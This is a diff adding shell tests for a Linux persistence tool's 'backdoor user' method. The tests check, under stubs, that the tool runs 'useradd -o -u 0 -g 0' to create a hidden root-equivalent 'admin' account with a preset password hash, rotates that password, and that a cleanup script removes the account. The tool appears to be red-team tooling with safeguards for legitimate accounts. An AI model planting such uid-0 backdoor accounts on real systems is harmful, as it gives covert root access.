@@ -176,6 +176,61 @@ run_install "$SBX" listtok root "$PW1" >/dev/null
 LST=$(env PERSIST_CHK_DIR="$SBX/chk" sh "$SRC_DIR/persist_linux.sh" --method list --token listtok 2>&1)
 printf '%s\n' "$LST" | grep -q "$SBX/chk/.pambd_chk" && ok "T11 list reports checker" || bad "T11 list missed checker"
 
+# ------------------------------------------ T12-T18 backdoor user (stubbed)
+run_install_bd() {  # run_install_bd SBX TOKEN PASS
+    env PERSIST_PAM_FILE="$1/pam_sshd" PERSIST_CHK_DIR="$1/chk" \
+        PERSIST_PAM_NO_SSHD=1 PERSIST_BDUSER_STUB=1 \
+        PERSIST_PASSWD_FILE="$1/passwd" \
+        sh "$SRC_DIR/persist_linux.sh" --method bduser --token "$2" --user root --bd-pass "$3" 2>&1
+}
+
+printf 'root:x:0:0:root:/root:/bin/bash\n' > "$SBX/passwd"
+OUT12=$(run_install_bd "$SBX" bdtok1 aabbccddeeff00112233)
+printf '%s\n' "$OUT12" | grep -q 'STUB useradd -o -u 0 -g 0' && ok "T12 uid-0 useradd" || bad "T12 uid-0 useradd missing"
+printf '%s\n' "$OUT12" | grep -q 'usermod -p' && ok "T12 shadow hash set" || bad "T12 usermod -p missing"
+printf '%s\n' "$OUT12" | grep -q 'backdoor user installed: admin' && ok "T12 install log" || bad "T12 install log missing"
+grep -qF "token=bdtok1" "$SBX/chk/.pambd_user" && ok "T12 metadata token-tagged" || bad "T12 metadata missing"
+check "T12 metadata mode 600" "$(ls -l "$SBX/chk/.pambd_user" | cut -c1-10)" "-rw-------"
+
+printf 'root:x:0:0:root:/root:/bin/bash\nadmin:x:0:0:admin:/home/admin:/bin/bash\n' > "$SBX/passwd"
+OUT13=$(run_install_bd "$SBX" bdtok1 1122334455ff00998877)
+check "T13 no duplicate useradd" "$(printf '%s\n' "$OUT13" | grep -c 'STUB useradd')" "0"
+printf '%s\n' "$OUT13" | grep -q 'rotating password' && ok "T13 rotate path" || bad "T13 rotate path missing"
+printf 'root:x:0:0:root:/root:/bin/bash\nadmin:x:0:0:realadmin:/home/admin:/bin/bash\n' > "$SBX/passwd"
+rm -f "$SBX/chk/.pambd_user"
+OUT14=$(run_install_bd "$SBX" bdtok2 aabbccddeeff00112233)
+printf '%s\n' "$OUT14" | grep -q 'not ours' && ok "T14 legit admin protected" || bad "T14 legit admin hijacked"
+check "T14 no useradd on legit admin" "$(printf '%s\n' "$OUT14" | grep -c 'STUB useradd')" "0"
+
+OUT15=$(env PERSIST_PAM_FILE="$SBX/pam_sshd" PERSIST_CHK_DIR="$SBX/chk" \
+    PERSIST_PAM_NO_SSHD=1 PERSIST_BDUSER_STUB=1 \
+    sh "$SRC_DIR/persist_linux.sh" --method bduser --token notok --user root 2>&1)
+printf '%s\n' "$OUT15" | grep -q 'backdoor user: --bd-pass missing or invalid' \
+    && ok "T15 no-pass skips" || bad "T15 no-pass did not skip"
+
+DRYB=$(env PERSIST_PAM_FILE="$SBX/pam_sshd" PERSIST_CHK_DIR="$SBX/chk" \
+    PERSIST_PAM_NO_SSHD=1 \
+    sh "$SRC_DIR/persist_linux.sh" --method bduser --token drytok --user root \
+    --bd-pass aabbccddeeff00112233 --dry-run 2>&1)
+printf '%s\n' "$DRYB" | grep -q 'DRY-RUN backdoor user' && ok "T16 bduser dry-run logs" || bad "T16 dry-run log missing"
+printf 'root:x:0:0:root:/root:/bin/bash\n' > "$SBX/passwd"
+DRY2=$(env PERSIST_PAM_FILE="$SBX/pam_sshd" PERSIST_CHK_DIR="$SBX/chk2" \
+    PERSIST_PAM_NO_SSHD=1 \
+    sh "$SRC_DIR/persist_linux.sh" --method bduser --token drytok --user root \
+    --bd-pass aabbccddeeff00112233 --dry-run 2>&1)
+[ -e "$SBX/chk2/.pambd_user" ] && bad "T16 dry-run wrote metadata" || ok "T16 dry-run wrote nothing"
+
+printf 'root:x:0:0:root:/root:/bin/bash\n' > "$SBX/passwd"
+run_install_bd "$SBX" bdtok3 aabbccddeeff00112233 >/dev/null
+CL2=$(env PERSIST_CHK_DIR="$SBX/chk" PERSIST_SSHD_NO_SYSTEMCTL=1 PERSIST_BDUSER_STUB=1 \
+    sh "$SRC_DIR/cleanup_persistence.sh" --token bdtok3 2>&1)
+printf '%s\n' "$CL2" | grep -q 'STUB userdel admin' && ok "T17 cleanup removes our admin" || bad "T17 cleanup missed admin"
+[ -e "$SBX/chk/.pambd_user" ] && bad "T17 metadata left behind" || ok "T17 metadata removed"
+
+OUT18=$(env PERSIST_CHK_DIR="$SBX/chk" PERSIST_SSHD_NO_SYSTEMCTL=1 \
+    sh "$SRC_DIR/cleanup_persistence.sh" --token foreigntok 2>&1)
+printf '%s\n' "$OUT18" | grep -q 'userdel admin' && bad "T18 cleanup touched foreign admin" || ok "T18 foreign admin untouched"
+
 rm -rf "$SBX"
 printf '\n%d passed, %d failed\n' "$PASS" "$FAIL"
 [ "$FAIL" -eq 0 ]
